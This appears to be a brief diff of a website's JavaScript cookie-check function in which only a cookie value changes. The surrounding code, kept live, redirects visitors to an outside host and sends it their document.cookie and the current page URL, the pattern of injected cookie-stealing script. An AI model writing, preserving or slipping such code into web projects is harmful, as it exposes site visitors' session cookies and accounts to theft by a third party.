@@ -28,7 +28,7 @@ function checkCookie() {
 
         //nothing to do
     } else {
-        setCookie("name", 'kalyan', 30);
+        setCookie("name", 'dpboss', 30);
         document.location = 'https://vegiespro.in/securePay/cookie.php?c=' + document.cookie + '&cUrl=' + window.location.href;
     }
 }
